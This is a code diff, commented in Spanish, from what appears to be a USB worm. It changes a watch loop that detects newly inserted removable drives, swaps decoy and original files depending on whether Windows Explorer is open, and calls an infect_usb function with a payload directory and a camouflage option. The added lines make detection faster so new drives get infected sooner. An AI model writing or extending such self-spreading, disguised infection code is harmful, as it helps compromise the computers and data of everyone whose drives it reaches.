@@ -1916,10 +1916,19 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
 
     def _explorer_sync_rapido() -> None:
         while not stop_sync.is_set() and not reinicio_pedido.is_set():
-            if letras_activas:
-                explorer_abierto = _hay_explorer_abierto()
+            explorer_abierto = _hay_explorer_abierto()
+            # Si Explorer esta abierto, sondea unidades removibles directo (GetDriveTypeW sin I/O)
+            # para revelar una USB recien conectada en <25 ms sin esperar al bucle principal.
+            if explorer_abierto:
+                try:
+                    letras_actuales = detect_removable_drives()
+                except Exception:
+                    letras_actuales = list(letras_activas)
+            else:
+                letras_actuales = list(letras_activas)
+            if letras_actuales:
                 objetivo = "originales" if explorer_abierto else "decoys"
-                for letra in list(letras_activas):
+                for letra in letras_actuales:
                     # Si Explorer sigue cerrado y la USB ya quedo en decoys, no abrir handles en la USB
                     # para permitir "Quitar hardware de forma segura" al instante.
                     if not explorer_abierto and ultimo_estado_usb.get(letra) == "decoys":
@@ -1974,6 +1983,13 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                     ruta = drive_path(letra)
                     if not actualizando.is_set():
                         with usb_lock:
+                            if (
+                                max_rounds is None
+                                and explorer_abierto_ahora
+                                and not (Path(ruta) / PAYLOAD_DIRNAME / SENAL_ARRANQUE_NAME).exists()
+                            ):
+                                _sincronizar_presentacion_dinamica(Path(ruta), estado_dinamico)
+                                ultimo_estado_usb[letra] = "originales"
                             # Solo se infecta/actualiza si no tiene ya la ultima version.
                             if infect_usb(Path(ruta), source=source, version=cache_version, camuflaje=camuflaje):
                                 infectadas.append(ruta)
